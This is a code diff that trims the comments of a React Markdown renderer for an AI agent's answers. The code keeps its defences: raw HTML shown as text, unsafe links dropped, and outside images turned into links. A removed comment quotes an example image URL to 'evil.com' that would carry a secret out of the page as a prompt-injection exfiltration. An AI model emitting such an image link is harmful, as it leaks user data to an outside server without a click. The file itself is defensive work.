@@ -2,18 +2,13 @@ import ReactMarkdown, { type Components } from 'react-markdown'
 import remarkGfm from 'remark-gfm'
 import { fileUrl, isImage } from './api'
 
-// Renders the agent's answer as Markdown, safely.
+// Renders the agent's answer as Markdown.
 //
-// The answer is written by a model, and the model reads data and tool output
-// that could contain hostile instructions ("prompt injection"). So we treat
-// the answer as untrusted:
-//
-// - Raw HTML is NOT rendered. react-markdown shows it as text by default, and
-//   we never add the rehype-raw plugin. So no <script>, no <iframe>.
-// - react-markdown also drops dangerous link targets such as javascript:.
-// - Images load ONLY from this conversation's own output files. Loading
-//   ![](https://evil.com/?q=SECRET) would send data to another server without
-//   anyone clicking anything, so any other image is shown as a plain link.
+// Security: model output is untrusted (prompt injection).
+// - Raw HTML renders as text (no rehype-raw).
+// - react-markdown drops unsafe URLs such as javascript:.
+// - Images load only from this conversation's outputs; others render as links
+//   (an image URL could exfiltrate data without a click).
 
 export default function Markdown({ text, conversationId }: { text: string; conversationId: string }) {
   const components: Components = {
@@ -28,10 +23,10 @@ export default function Markdown({ text, conversationId }: { text: string; conve
       )
     },
     a: ({ href, children }) => {
-      // A link to one of our files ("outputs/data.csv") becomes a download.
+      // Links to this conversation's outputs become downloads.
       const url = href ? fileUrl(conversationId, href) : null
       if (url) return <a href={url} download>{children}</a>
-      // Other links open in a new tab, without telling the site where we came from.
+      // Other links: new tab, no referrer.
       return (
         <a href={href} target="_blank" rel="noreferrer">
           {children}
@@ -42,7 +37,6 @@ export default function Markdown({ text, conversationId }: { text: string; conve
 
   return (
     <div className="markdown">
-      {/* remark-gfm adds GitHub's extras: tables, ~~strikethrough~~, task lists */}
       <ReactMarkdown remarkPlugins={[remarkGfm]} components={components}>
         {text}
       </ReactMarkdown>
